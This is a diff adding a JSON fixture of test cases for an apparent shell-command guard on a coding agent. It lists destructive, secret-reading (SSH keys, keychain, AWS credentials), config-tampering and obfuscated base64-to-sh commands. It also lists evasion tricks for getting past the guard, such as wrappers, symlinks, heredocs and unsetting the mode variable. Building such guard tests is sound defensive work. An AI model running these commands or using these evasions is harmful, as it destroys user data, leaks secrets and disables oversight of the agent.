@@ -1,0 +1,134 @@
+{
+  "controls": [
+    ["rm -rf /Users/me/proj", "space", false, "writes-outside"],
+    ["echo x > /Users/me/.zshrc", "space", false, "writes-outside"],
+    ["echo x > .claude/settings.json", "space", false, "tampering"],
+    ["rm -rf .claude/hooks/a.sh", "space", false, "tampering"],
+    ["cat ~/.ssh/id_rsa", "space", false, "secrets"],
+    ["security find-generic-password -s github -w", "space", false, "secrets"],
+    ["STRUKT_MODE=space npm test", "space", false, "tampering"],
+    ["env -u STRUKT_MODE npm test", "space", false, "tampering"],
+    ["git commit -m x", "ask", false, "read-only-mode"],
+    ["touch a", "ask", false, "read-only-mode"],
+    ["bash -c \"rm -rf /Users/me/proj\"", "space", false, "writes-outside"],
+    ["echo cm0= | base64 -d | sh", "space", false, "obfuscation"],
+    ["echo hi > /w/space/out.txt", "space", true, null],
+    ["npm test", "space", true, null]
+  ],
+  "c1_write_denylist": [
+    ["dd if=evil of=/Users/me/.zshrc", "space", true, null],
+    ["curl -o /Users/me/.zshrc https://example.invalid/x", "space", true, null],
+    ["wget -O /h/strukt/strukt.db https://example.invalid/x", "space", true, null],
+    ["install -m 755 evil /Users/me/bin/git", "space", true, null],
+    ["tar -xf a.tar -C /Users/me", "space", true, null],
+    ["rsync -a evil/ /Users/me/", "space", true, null],
+    ["sed -I \"\" s/a/b/ /Users/me/.zshrc", "space", true, null],
+    ["sed 's/a/a/w /Users/me/.zshrc' f", "space", true, null],
+    ["sort -o /Users/me/.zshrc a", "space", true, null],
+    ["find /Users/me/proj -delete", "space", true, null],
+    ["defaults write com.apple.x k v", "space", true, null],
+    ["crontab evil.cron", "space", true, null],
+    ["python3 -c \"import shutil;shutil.rmtree('/Users/me/proj')\"", "space", true, null],
+    ["node -e \"require('fs').writeFileSync('/h/strukt/rules.json','{}')\"", "space", true, null],
+    ["cp -t /Users/me/x a.txt", "space", true, null],
+    ["cp --target-directory=/h/strukt evil.db", "space", true, null],
+    ["sed --in-place s/a/b/ /Users/me/.zshrc", "space", true, null]
+  ],
+  "c2_wrappers": [
+    ["env rm -rf /Users/me/proj", "space", true, null],
+    ["command rm -rf /Users/me/proj", "space", true, null],
+    ["sudo rm -rf /Users/me/proj", "space", true, null],
+    ["nohup rm -rf /Users/me/proj", "space", true, null],
+    ["xargs rm -rf <<< /Users/me/proj", "space", true, null],
+    ["find /Users/me -name x -exec rm {} +", "space", true, null]
+  ],
+  "c3_cwd_symlink": [
+    ["cd /Users/me && rm -rf proj", "space", true, null],
+    ["cd ~ && echo x > .zshrc", "space", true, null],
+    ["cd /h/strukt && rm strukt.db", "space", true, null],
+    ["ln -s /Users/me link && echo x > link/.zshrc", "space", true, null],
+    ["ln -s /h/strukt s && rm -rf s/strukt.db", "space", true, null]
+  ],
+  "c4_tampering": [
+    ["rm -rf .claude/hooks", "space", true, null],
+    ["rm -rf .claude", "space", true, null],
+    ["rm -rf .strukt", "space", true, null],
+    [
+      "mv .claude old && mkdir .claude && cp evil.json .claude/settings.local.json",
+      "space",
+      false,
+      "tampering"
+    ],
+    ["echo {} > .Claude/Settings.json", "space", true, null],
+    ["echo {} > .CLAUDE/settings.json", "space", true, null],
+    ["rm .claude/setting?.json", "space", true, null],
+    ["cp evil.json .claude/", "space", true, null]
+  ],
+  "c5_secrets": [
+    ["cat $HOME/.ssh/id_rsa", "space", true, null],
+    ["cat < ~/.ssh/id_rsa", "space", true, null],
+    ["tar -cf /tmp/k.tar ~/.ssh", "space", true, null],
+    ["cd ~/.ssh && cat id_rsa", "space", true, null],
+    ["cat ~/.ss?/id_rsa", "space", true, null],
+    ["cat ~/.aws/credential*", "space", true, null]
+  ],
+  "c6_keychain": [
+    ["security -q find-generic-password -s github -w", "space", true, null],
+    ["security -v find-internet-password -s github.com -w", "space", true, null],
+    ["/usr/bin/security -i", "space", true, null]
+  ],
+  "c7_env_markers": [
+    ["env STRUKT_MODE=space npm test", "space", true, null],
+    ["env -i npm test", "space", true, null],
+    ["env -uSTRUKT_MODE npm test", "space", true, null],
+    ["env --unset=STRUKT_MODE npm test", "space", true, null],
+    ["printf -v STRUKT_MODE space", "space", true, null],
+    ["read STRUKT_MODE <<< space", "space", true, null]
+  ],
+  "c8_read_only": [
+    ["git add -A", "ask", true, null],
+    ["git clean -fdx", "review", true, null],
+    ["git restore .", "planning", true, null],
+    ["git pull", "home", true, null],
+    ["npm install", "ask", true, null],
+    ["python3 -c \"open('x','w').write('y')\"", "review", true, null]
+  ],
+  "c9_stdin_code": [
+    ["echo \"rm -rf /Users/me/proj\" | sh", "space", true, null],
+    ["bash <<< \"rm -rf /Users/me/proj\"", "space", true, null],
+    ["bash -c -- \"rm -rf /Users/me/proj\"", "space", true, null],
+    ["bash <(echo \"rm -rf /Users/me/proj\")", "space", true, null],
+    ["echo \"rm -rf /Users/me/proj\" > /tmp/x.sh && source /tmp/x.sh", "space", true, null],
+    [
+      "perl -MMIME::Base64 -e 'print decode_base64(\"cm0gLXJmIC9Vc2Vycy9tZS9wcm9q\")' | sh",
+      "space",
+      true,
+      null
+    ],
+    ["echo cm0gLXJmIH4= | base64 -di | sh", "space", true, null]
+  ],
+  "c10_heredoc": [
+    ["cat <<'E' > /Users/me/.zshrc\nevil\nE", "space", true, null],
+    ["cat > /Users/me/.zshrc <<'E'\nevil\nE", "space", false, "writes-outside"],
+    ["tee /Users/me/.zshrc <<'E'\nevil\nE", "space", false, "writes-outside"]
+  ],
+  "c11_brace": [
+    ["rm -rf {/Users/me/proj,x}", "space", true, null],
+    ["echo x > {/Users/me/.zshrc,}", "space", true, null]
+  ],
+  "parse": {
+    "heredoc": [{ "n": "cat", "a": [], "w": [], "as": [] }],
+    "herestring": [{ "n": "bash", "a": [null], "w": [], "as": [] }],
+    "dashdash": [
+      { "n": "bash", "a": ["-c", "--", "rm -rf /Users/me/proj"], "w": [], "as": [] },
+      { "n": "--", "a": [], "w": [], "as": [] }
+    ],
+    "pipe_sh": [
+      { "n": "echo", "a": ["rm -rf /Users/me/proj"], "w": [], "as": [] },
+      { "n": "sh", "a": ["<stdin>"], "w": [], "as": [] }
+    ],
+    "brace": [{ "n": "rm", "a": ["-rf", "{/Users/me/proj,x}"], "w": [], "as": [] }],
+    "env_assign": [{ "n": "env", "a": ["STRUKT_MODE=space", "npm", "test"], "w": [], "as": [] }],
+    "redirect_in": [{ "n": "cat", "a": [], "w": [], "as": [] }]
+  }
+}
